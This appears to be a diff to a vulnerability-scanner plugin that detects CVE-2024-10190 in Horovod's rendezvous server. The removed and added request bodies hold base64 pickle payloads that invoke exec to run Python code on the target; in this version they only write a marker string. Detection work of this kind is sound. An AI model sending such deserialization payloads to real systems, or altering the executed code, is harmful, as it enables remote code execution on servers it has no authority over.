@@ -60,23 +60,12 @@ actions: {
         value: "application/octet-stream"
       }
     ]
-    data: "gASVJAEAAAAAAABdlIwIYnVpbHRpbnOUjARleGVjlJOUWAEBAAAKaW1wb3J0IGluc3BlY3QKZiA9IGluc3BlY3QuY3VycmVudGZyYW1lKCkKd2hpbGUgZjoKICAgIGlmICJzZWxmIiBpbiBmLmZfbG9jYWxzIGFuZCBoYXNhdHRyKGYuZl9sb2NhbHNbInNlbGYiXSwgInNlcnZlciIpOgogICAgICAgIGYuZl9sb2NhbHNbInNlbGYiXS5zZXJ2ZXIuY2FjaGVbImN2ZV8yMDI0XzEwMTkwIl0gPSB7InByb29mIjogYiJDVkUtMjAyNC0xMDE5MF9SQ0VfQ09ORklSTUVEIn0KICAgICAgICBicmVhawogICAgZiA9IGYuZl9iYWNrCpSFlFKUhpQu"
-    response: {
-      http_status: 200
-    }
-  }
-}
-
-actions: {
-  name: "verify_deserialization_execution"
-  http_request: {
-    method: GET
-    uri: "/cve_2024_10190/proof"
+    data: "gASVqQEAAAAAAAB9lCiMCWFkZHJlc3Nlc5SMCGJ1aWx0aW5zlIwEZXhlY5STlFhhAQAACmltcG9ydCBpbnNwZWN0CmYgPSBpbnNwZWN0LmN1cnJlbnRmcmFtZSgpCndoaWxlIGY6CiAgICBpZiAic2VsZiIgaW4gZi5mX2xvY2FsczoKICAgICAgICBmLmZfbG9jYWxzWyJzZWxmIl0uc2VuZF9yZXNwb25zZSgyMDApCiAgICAgICAgZi5mX2xvY2Fsc1sic2VsZiJdLnNlbmRfaGVhZGVyKCJDb250ZW50LUxlbmd0aCIsICIxOCIpCiAgICAgICAgZi5mX2xvY2Fsc1sic2VsZiJdLmVuZF9oZWFkZXJzKCkKICAgICAgICBmLmZfbG9jYWxzWyJzZWxmIl0ud2ZpbGUud3JpdGUoKCJUU1VOQU1JXyIgKyBzdHIoMTMzNyoxMzM3KjEzMzcpKS5lbmNvZGUoInV0Zi04IikpCiAgICAgICAgYnJlYWsKICAgIGYgPSBmLmZfYmFjawqUhZRSlIwKc2VjcmV0X2tleZSMCWxvY2FsaG9zdJR1Lg=="
     response: {
       http_status: 200
       expect_all: {
         conditions: [
-          { body: {} contains: "CVE-2024-10190_RCE_CONFIRMED" }
+          { body: {} contains: "TSUNAMI_2389979753" }
         ]
       }
     }
@@ -90,7 +79,6 @@ actions: {
 workflows: {
   actions: [
     "fingerprint_horovod_rendezvous",
-    "probe_deserialization",
-    "verify_deserialization_execution"
+    "probe_deserialization"
   ]
 }
